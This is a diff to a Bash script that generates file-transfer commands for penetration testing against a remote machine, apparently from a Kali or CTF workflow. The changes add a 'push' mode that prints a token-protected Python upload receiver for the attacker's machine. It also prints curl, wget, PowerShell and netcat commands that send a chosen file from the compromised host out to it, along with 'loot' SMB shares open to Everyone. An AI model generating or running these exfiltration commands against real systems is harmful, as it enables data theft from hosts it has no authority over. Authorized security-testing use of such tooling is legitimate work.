@@ -4,18 +4,20 @@ set -euo pipefail
 
 usage() {
   printf '%s\n' \
-    'Usage: bash remote_fetch.sh [--ip HOST] [--port PORT] [--file PATH] [--os linux|windows]' \
+    'Usage: bash remote_fetch.sh [--mode pull|push] [--ip HOST] [--port PORT] [--file PATH] [--os linux|windows]' \
     '' \
-    'Generate remote-serve and local-download command pairs.' \
+    'Generate serve/receive and transfer command pairs for Pull or Push mode.' \
     'Omit options to enter the missing values interactively.' \
     '' \
-    '  --ip HOST       Remote IP address or hostname' \
-    '  --port PORT     Remote listening port (default: 8000)' \
-    '  --file PATH     Full path to the remote file' \
+    '  --mode MODE     Transfer mode: pull (Remote serves -> Local downloads)' \
+    '                                 push (Local receives <- Remote uploads)' \
+    '  --ip HOST       Server IP/hostname (Remote IP in pull; Local/Kali IP in push)' \
+    '  --port PORT     Listening port on the server side (default: 8000)' \
+    '  --file PATH     Full path to the file on the remote machine' \
     '  --os OS         Remote OS: linux or windows' \
     '  -h, --help      Show this help' \
     '' \
-    'Local requirements: Bash 4+. No Python or companion files required.' \
+    'Local requirements: Bash 4+. No companion files required.' \
     'Generated commands require the indicated tools on the machine where you run them.'
 }
 
@@ -49,21 +51,46 @@ url_encode() {
   done
 }
 
+gen_token() {
+  if [[ -r /dev/urandom ]] && command -v od >/dev/null 2>&1; then
+    od -An -tx1 -N12 /dev/urandom | tr -d ' \n'
+  else
+    printf '%04x%04x%04x%04x' "$RANDOM" "$RANDOM" "$RANDOM" "$RANDOM"
+  fi
+}
+
+detect_local_ip() {
+  if command -v ip >/dev/null 2>&1; then
+    local tun_ip
+    tun_ip="$(ip -4 addr show tun0 2>/dev/null | awk '/inet / {print $2}' | cut -d/ -f1 | head -n 1 || true)"
+    if [[ -n "$tun_ip" ]]; then
+      printf '%s' "$tun_ip"
+      return
+    fi
+    ip -o -4 addr show 2>/dev/null | awk '$2 != "lo" {print $4}' | cut -d/ -f1 | head -n 1 || true
+  fi
+}
+
 option() { printf '\n  %s\n    %s\n' "$1" "$2"; }
 
-remote_ip='' port='' remote_filepath='' remote_os=''
+mode='' server_ip='' port='' remote_filepath='' remote_os=''
 while (( $# )); do
   case "$1" in
     -h|--help) usage; exit 0 ;;
-    --ip|--port|--file|--os)
+    --mode|--ip|--local-ip|--port|--file|--os)
       (( $# >= 2 )) || die "Missing value for $1"
       [[ -n "$2" && "$2" != --* ]] || die "Missing value for $1"
       case "$1" in
-        --ip) remote_ip="$2" ;; --port) port="$2" ;;
-        --file) remote_filepath="$2" ;; --os) remote_os="$2" ;;
+        --mode) mode="$2" ;;
+        --ip|--local-ip) server_ip="$2" ;;
+        --port) port="$2" ;;
+        --file) remote_filepath="$2" ;;
+        --os) remote_os="$2" ;;
       esac
       shift 2 ;;
-    --ip=*) remote_ip="${1#*=}"; [[ -n "$remote_ip" ]] || die 'Missing value for --ip'; shift ;;
+    --mode=*) mode="${1#*=}"; [[ -n "$mode" ]] || die 'Missing value for --mode'; shift ;;
+    --ip=*) server_ip="${1#*=}"; [[ -n "$server_ip" ]] || die 'Missing value for --ip'; shift ;;
+    --local-ip=*) server_ip="${1#*=}"; [[ -n "$server_ip" ]] || die 'Missing value for --local-ip'; shift ;;
     --port=*) port="${1#*=}"; [[ -n "$port" ]] || die 'Missing value for --port'; shift ;;
     --file=*) remote_filepath="${1#*=}"; [[ -n "$remote_filepath" ]] || die 'Missing value for --file'; shift ;;
     --os=*) remote_os="${1#*=}"; [[ -n "$remote_os" ]] || die 'Missing value for --os'; shift ;;
@@ -72,39 +99,69 @@ while (( $# )); do
 done
 
 if (( BASH_VERSINFO[0] < 4 )); then die 'Bash 4 or newer is required.'; fi
+if [[ -n "$mode" && "$mode" != pull && "$mode" != push ]]; then
+  die '--mode must be pull or push.'
+fi
 if [[ -n "$port" ]]; then valid_port "$port" || die 'Port must be from 1 to 65535.'; fi
 if [[ -n "$remote_os" && "$remote_os" != linux && "$remote_os" != windows ]]; then
   die '--os must be linux or windows.'
 fi
 
-printf '\nRemote Fetch — standalone Bash\nGenerate remote-serve + local-download command pairs\n'
-if [[ -z "$remote_ip" ]]; then
-  prompt 'Remote machine IP / hostname'
-  remote_ip="$REPLY"
+printf '\nRemote Fetch (srvf) — standalone Bash\n'
+printf 'Note: This script only generates commands; it does not start servers or transfer files itself.\n'
+
+while [[ -z "$mode" ]]; do
+  printf '\nSelect Transfer Mode:\n' >&2
+  printf '  [1] Pull  (Server on REMOTE machine | Connection: Local -> Remote)\n' >&2
+  printf '  [2] Push  (Server on LOCAL/Kali     | Connection: Remote -> Local)\n' >&2
+  prompt 'Enter number' 1
+  case "$REPLY" in
+    1) mode=pull ;;
+    2) mode=push ;;
+    *) printf 'Invalid selection. Enter 1 or 2.\n' >&2 ;;
+  esac
+done
+
+if [[ -z "$server_ip" ]]; then
+  if [[ "$mode" == pull ]]; then
+    prompt 'Remote machine IP / hostname (where server runs)'
+  else
+    default_local_ip="$(detect_local_ip)"
+    prompt 'Local (Kali) IP / hostname (where receiver runs)' "$default_local_ip"
+  fi
+  server_ip="$REPLY"
 fi
-[[ -n "$remote_ip" ]] || die 'IP address is required.'
+[[ -n "$server_ip" ]] || die 'IP address is required.'
+
 while [[ -z "$port" ]]; do
-  prompt 'Port to host on the remote' 8000
+  if [[ "$mode" == pull ]]; then
+    prompt 'Port to host on the REMOTE machine' 8000
+  else
+    prompt 'Port to listen on the LOCAL (Kali) receiver' 8000
+  fi
   if valid_port "$REPLY"; then port="$REPLY"; else printf 'Invalid port. Enter 1-65535.\n' >&2; fi
 done
 port="$((10#$port))"
+
 if [[ -z "$remote_filepath" ]]; then
-  prompt 'Full path to file on remote'
+  prompt 'Full path to file on the REMOTE machine'
   remote_filepath="$REPLY"
 fi
 [[ -n "$remote_filepath" ]] || die 'File path is required.'
+
 while [[ -z "$remote_os" ]]; do
-  printf '\nTarget machine OS:\n  [1] Linux / Unix\n  [2] Windows\n' >&2
+  printf '\nRemote machine OS:\n  [1] Linux / Unix\n  [2] Windows\n' >&2
   prompt 'Enter number'
   case "$REPLY" in
     1) remote_os=linux ;; 2) remote_os=windows ;;
     *) printf 'Invalid selection. Enter 1 or 2.\n' >&2 ;;
   esac
 done
-for value in "$remote_ip" "$remote_filepath"; do
+
+for value in "$server_ip" "$remote_filepath"; do
   [[ "$value" != *$'\n'* && "$value" != *$'\r'* ]] || die 'Inputs must be a single line.'
 done
-[[ "$remote_ip" != -* && "$remote_ip" != *[[:space:]/]* ]] || die 'Enter an IP address or hostname, without a scheme or path.'
+[[ "$server_ip" != -* && "$server_ip" != *[[:space:]/]* ]] || die 'Enter an IP address or hostname, without a scheme or path.'
 
 if [[ "$remote_os" == windows ]]; then
   normalized_path="${remote_filepath//\\//}"
@@ -128,57 +185,138 @@ fi
 
 q_dir="$(sh_quote "$remote_dir")"
 q_filename="$(sh_quote "$remote_filename")"
+q_filepath="$(sh_quote "$remote_filepath")"
 ps_dir="$(ps_quote "$remote_dir")"
 ps_filename="$(ps_quote "$remote_filename")"
-url_host="$remote_ip"
+ps_filepath="$(ps_quote "$remote_filepath")"
+url_host="$server_ip"
 if [[ "$url_host" == *:* && "$url_host" != \[*\] ]]; then url_host="[$url_host]"; fi
 encoded_filename="$(url_encode "$remote_filename")"
-http_url="http://$url_host:$port/$encoded_filename"
-ftp_url="ftp://$url_host:$port/$encoded_filename"
 
-printf '\nSTEP 1 — Run on the REMOTE machine\n(Pick one based on the tools available.)\n'
-if [[ "$remote_os" == linux ]]; then
-  option 'Python3 HTTP (built-in)' "cd -- $q_dir && python3 -m http.server $port"
-  option 'Python2 HTTP (built-in)' "cd -- $q_dir && python2 -m SimpleHTTPServer $port"
-  option 'PHP HTTP (if installed)' "cd -- $q_dir && php -S 0.0.0.0:$port"
-  option 'Ruby HTTP (if installed)' "cd -- $q_dir && ruby -run -e httpd . -p $port"
-  option 'Busybox HTTP (if installed)' "cd -- $q_dir && busybox httpd -f -p $port"
-  option 'Netcat (Raw TCP)' "cd -- $q_dir && nc -lp $port < $q_filename"
-  option 'Python3 FTP (requires pyftpdlib)' "python3 -m pyftpdlib -p $port -d $q_dir"
-  option 'Impacket SMB (requires impacket; port 445)' "impacket-smbserver -smb2support loot $q_dir"
-else
-  cmd_dir="$(cmd_quote "$remote_dir")"
-  cmd_filename="$(cmd_quote "$remote_filename")"
-  option 'Python3 HTTP (CMD; if installed)' "cd /d $cmd_dir && python -m http.server $port"
-  option 'PHP HTTP (CMD; if installed)' "cd /d $cmd_dir && php -S 0.0.0.0:$port"
-  # A literal template keeps PowerShell variables out of Bash expansion.
-  # Serve the selected file only; URL paths never become filesystem paths.
-  IFS= read -r ps_http <<'POWERSHELL'
+if [[ "$mode" == pull ]]; then
+  http_url="http://$url_host:$port/$encoded_filename"
+  ftp_url="ftp://$url_host:$port/$encoded_filename"
+
+  printf '\n================================================================\n'
+  printf 'Mode:       PULL (Remote serves -> Local downloads)\n'
+  printf 'Server on:  REMOTE (%s:%s)\n' "$server_ip" "$port"
+  printf 'Direction:  Local (Kali) -> Remote\n'
+  printf 'Full URL:   %s\n' "$http_url"
+  printf 'Note:       Pull mode generates download commands only; it does NOT accept HTTP POST uploads.\n'
+  printf '================================================================\n'
+
+  printf '\nSTEP 1 — Run on the REMOTE machine (starts the server)\n(Pick one based on the tools available.)\n'
+  if [[ "$remote_os" == linux ]]; then
+    option 'Python3 HTTP (built-in)' "cd -- $q_dir && python3 -m http.server $port"
+    option 'Python2 HTTP (built-in)' "cd -- $q_dir && python2 -m SimpleHTTPServer $port"
+    option 'PHP HTTP (if installed)' "cd -- $q_dir && php -S 0.0.0.0:$port"
+    option 'Ruby HTTP (if installed)' "cd -- $q_dir && ruby -run -e httpd . -p $port"
+    option 'Busybox HTTP (if installed)' "cd -- $q_dir && busybox httpd -f -p $port"
+    option 'Netcat (Raw TCP)' "cd -- $q_dir && nc -lp $port < $q_filename"
+    option 'Python3 FTP (requires pyftpdlib)' "python3 -m pyftpdlib -p $port -d $q_dir"
+    option 'Impacket SMB (requires impacket; port 445)' "impacket-smbserver -smb2support loot $q_dir"
+  else
+    cmd_dir="$(cmd_quote "$remote_dir")"
+    cmd_filename="$(cmd_quote "$remote_filename")"
+    option 'Python3 HTTP (CMD; if installed)' "cd /d $cmd_dir && python -m http.server $port"
+    option 'PHP HTTP (CMD; if installed)' "cd /d $cmd_dir && php -S 0.0.0.0:$port"
+    # A literal template keeps PowerShell variables out of Bash expansion.
+    # Serve the selected file only; URL paths never become filesystem paths.
+    IFS= read -r ps_http <<'POWERSHELL'
 $l=[Net.Sockets.TcpListener]%s;$l.Start();try{while($true){$c=$l.AcceptTcpClient();try{$s=$c.GetStream();$b=New-Object byte[] 4096;$n=$s.Read($b,0,$b.Length);$req=[Text.Encoding]::ASCII.GetString($b,0,$n);$path=[Uri]::UnescapeDataString(($req.Split(' ')[1].Split('?')[0]));$f=Join-Path %s %s;if($path -ceq ('/'+%s) -and (Test-Path -LiteralPath $f -PathType Leaf)){$data=[IO.File]::ReadAllBytes($f);$h="HTTP/1.1 200 OK`r`nContent-Length: $($data.Length)`r`nConnection: close`r`n`r`n";$hb=[Text.Encoding]::ASCII.GetBytes($h);$s.Write($hb,0,$hb.Length);$s.Write($data,0,$data.Length)}else{$hb=[Text.Encoding]::ASCII.GetBytes("HTTP/1.1 404 Not Found`r`nContent-Length: 0`r`nConnection: close`r`n`r`n");$s.Write($hb,0,$hb.Length)}}finally{$c.Close()}}}finally{$l.Stop()}
 POWERSHELL
-  printf -v ps_http "$ps_http" "$port" "$ps_dir" "$ps_filename" "$ps_filename"
-  option 'PowerShell HTTP (No-Admin)' "$ps_http"
-  netcat_cmd=".\nc64.exe -lp $port < $cmd_filename"
-  option 'Netcat (PowerShell; binary-safe CMD redirection)' "Set-Location -LiteralPath $ps_dir; cmd /c $(ps_quote "$netcat_cmd")"
-  option 'Netcat (CMD fallback)' "cd /d $cmd_dir && .\nc64.exe -lp $port < $cmd_filename"
-  option 'Native SMB Share (Admin; port 445)' "New-SmbShare -Name 'loot' -Path $ps_dir -FullAccess 'Everyone'"
-fi
+    printf -v ps_http "$ps_http" "$port" "$ps_dir" "$ps_filename" "$ps_filename"
+    option 'PowerShell HTTP (No-Admin)' "$ps_http"
+    netcat_cmd=".\nc64.exe -lp $port < $cmd_filename"
+    option 'Netcat (PowerShell; binary-safe CMD redirection)' "Set-Location -LiteralPath $ps_dir; cmd /c $(ps_quote "$netcat_cmd")"
+    option 'Netcat (CMD fallback)' "cd /d $cmd_dir && .\nc64.exe -lp $port < $cmd_filename"
+    option 'Native SMB Share (Admin; port 445)' "New-SmbShare -Name 'loot' -Path $ps_dir -FullAccess 'Everyone'"
+  fi
 
-printf '\nSTEP 2 — Run on YOUR (local) machine\n'
-printf '\nHTTP Options:\n'
-option wget "wget -q --show-progress -O $q_filename $(sh_quote "$http_url")"
-option curl "curl -fsSL $(sh_quote "$http_url") -o $q_filename"
-printf '\nNetcat Options:\n'
-option netcat "nc $(sh_quote "$remote_ip") $port > $q_filename"
-printf '\nSMB Options (uses port 445, not the HTTP/Netcat port):\n'
-smb_filename="${remote_filename//\\/\\\\}"
-smb_filename="${smb_filename//\"/\\\"}"
-smb_get="get \"$smb_filename\" \"$smb_filename\""
-option smbclient "smbclient $(sh_quote "//$url_host/loot") -c $(sh_quote "$smb_get")"
-option mount "sudo mount -t cifs $(sh_quote "//$url_host/loot") /mnt -o guest && cp -- $(sh_quote "/mnt/$remote_filename") ."
-if [[ "$remote_os" == linux ]]; then
-  printf '\nFTP Options:\n'
-  option 'wget (ftp)' "wget --no-passive-ftp $(sh_quote "$ftp_url") -O $q_filename"
-  option 'curl (ftp)' "curl -u anonymous:anonymous $(sh_quote "$ftp_url") -o $q_filename"
+  printf '\nSTEP 2 — Run on YOUR (local) machine (downloads the file)\n'
+  printf '\nHTTP Options:\n'
+  option wget "wget -q --show-progress -O $q_filename $(sh_quote "$http_url")"
+  option curl "curl -fsSL $(sh_quote "$http_url") -o $q_filename"
+  printf '\nNetcat Options:\n'
+  option netcat "nc $(sh_quote "$server_ip") $port > $q_filename"
+  printf '\nSMB Options (uses port 445, not the HTTP/Netcat port):\n'
+  smb_filename="${remote_filename//\\/\\\\}"
+  smb_filename="${smb_filename//\"/\\\"}"
+  smb_get="get \"$smb_filename\" \"$smb_filename\""
+  option smbclient "smbclient $(sh_quote "//$url_host/loot") -c $(sh_quote "$smb_get")"
+  option mount "sudo mount -t cifs $(sh_quote "//$url_host/loot") /mnt -o guest && cp -- $(sh_quote "/mnt/$remote_filename") ."
+  if [[ "$remote_os" == linux ]]; then
+    printf '\nFTP Options:\n'
+    option 'wget (ftp)' "wget --no-passive-ftp $(sh_quote "$ftp_url") -O $q_filename"
+    option 'curl (ftp)' "curl -u anonymous:anonymous $(sh_quote "$ftp_url") -o $q_filename"
+  fi
+  printf '\nRemote:     %s:%s\nFile:       %s\nLocal save: ./%s\n\n' "$server_ip" "$port" "$remote_filepath" "$remote_filename"
+
+else
+  auth_token="$(gen_token)"
+  push_url="http://$url_host:$port/upload/$encoded_filename"
+  sudo_prefix=""
+  if (( port < 1024 )); then
+    sudo_prefix="sudo "
+  fi
+
+  printf '\n================================================================\n'
+  printf 'Mode:       PUSH (Local receives <- Remote uploads)\n'
+  printf 'Server on:  LOCAL / Kali (%s:%s)\n' "$server_ip" "$port"
+  printf 'Direction:  Remote -> Local (Kali)\n'
+  printf 'Full URL:   %s\n' "$push_url"
+  printf 'Auth Token: %s\n' "$auth_token"
+  printf 'Save Dir:   ./loot/ (fixed directory; path traversal blocked)\n'
+  printf 'Max Size:   100 MiB (104857600 bytes)\n'
+  printf 'Note:       Receiver MUST accept raw HTTP POST body; standard python3 -m http.server does NOT work.\n'
+  printf '            For untrusted networks, wrap with HTTPS (e.g. reverse proxy / TLS).\n'
+  printf '================================================================\n'
+
+  printf '\nSTEP 1 — Run on YOUR (local/Kali) machine FIRST (starts the receiver)\n'
+  IFS= read -r -d '' py_receiver <<'PYEOF' || true
+%spython3 -c "from http.server import BaseHTTPRequestHandler,HTTPServer;import hashlib,os;os.makedirs('loot',exist_ok=True);T='%s';M=104857600
+class H(BaseHTTPRequestHandler):
+ def do_POST(self):
+  if self.headers.get('X-Auth-Token')!=T:self.send_error(403,'Forbidden');return
+  if not self.path.startswith('/upload/'):self.send_error(404,'Not Found');return
+  n=int(self.headers.get('Content-Length',-1))
+  if n<0 or n>M:self.send_error(413,'Invalid or oversized payload');return
+  name=os.path.basename(self.path[8:].split('?')[0]) or 'upload.bin'
+  dest=os.path.join('loot',name)
+  data=self.rfile.read(n)
+  with open(dest,'wb') as f:f.write(data)
+  h=hashlib.sha256(data).hexdigest()
+  print(f'[+] Saved {dest} ({len(data)} bytes) sha256={h}')
+  self.send_response(200);self.end_headers();self.wfile.write(b'OK')
+HTTPServer(('0.0.0.0',%s),H).serve_forever()"
+PYEOF
+  printf -v py_receiver "$py_receiver" "$sudo_prefix" "$auth_token" "$port"
+  option 'Python3 Raw-POST Receiver (Token auth + 100MiB limit + ./loot/ sandbox)' "$py_receiver"
+  option 'Netcat Receiver (Raw TCP fallback; no auth/HTTP)' "${sudo_prefix}mkdir -p loot && nc -lnvp $port > $(sh_quote "loot/$remote_filename")"
+
+  printf '\nSTEP 2 — Run on the REMOTE machine (pushes the file to Kali)\n'
+  if [[ "$remote_os" == windows ]]; then
+    ps_push_url="$(ps_quote "$push_url")"
+    ps_token="$(ps_quote "$auth_token")"
+    ps_cmd="\$wc=New-Object Net.WebClient;\$wc.Headers.Add('X-Auth-Token',$ps_token);\$b=[IO.File]::ReadAllBytes($ps_filepath);[Text.Encoding]::ASCII.GetString(\$wc.UploadData($ps_push_url,'POST',\$b))"
+    option 'PowerShell (Net.WebClient UploadData)' "$ps_cmd"
+    option 'CMD wrapping PowerShell' "powershell -NoP -Command $(cmd_quote "$ps_cmd")"
+    option 'Windows curl.exe (if available / CLM fallback)' "curl.exe -fsS -X POST -H $(cmd_quote "X-Auth-Token: $auth_token") --data-binary @$(cmd_quote "$remote_filepath") $(cmd_quote "$push_url")"
+    option 'Netcat (matches Netcat Receiver above)' ".\nc64.exe $server_ip $port < $(cmd_quote "$remote_filepath")"
+  else
+    option 'curl (Raw POST)' "curl -fsS -X POST -H $(sh_quote "X-Auth-Token: $auth_token") --data-binary @${q_filepath} $(sh_quote "$push_url")"
+    option 'wget (Raw POST)' "wget -qO- --header=$(sh_quote "X-Auth-Token: $auth_token") --post-file=${q_filepath} $(sh_quote "$push_url")"
+    option 'Netcat (matches Netcat Receiver above)' "nc $(sh_quote "$server_ip") $port < $q_filepath"
+  fi
+
+  printf '\nSTEP 3 — Verify all 3 success states:\n'
+  printf '  1. Request succeeded:  Remote command prints "OK" with exit code 0\n'
+  printf '  2. File saved locally: Kali prints "[+] Saved loot/%s (... bytes) sha256=..."\n' "$remote_filename"
+  printf '  3. Checksum matches:   Compare Kali sha256 with remote hash:\n'
+  if [[ "$remote_os" == windows ]]; then
+    printf '       Remote (PowerShell): (Get-FileHash -LiteralPath %s -Algorithm SHA256).Hash.ToLower()\n' "$ps_filepath"
+  else
+    printf '       Remote (Linux):      sha256sum %s\n' "$q_filepath"
+  fi
+  printf '       Local  (Kali):       sha256sum %s\n\n' "$(sh_quote "loot/$remote_filename")"
 fi
-printf '\nRemote:     %s:%s\nFile:       %s\nLocal save: ./%s\n\n' "$remote_ip" "$port" "$remote_filepath" "$remote_filename"
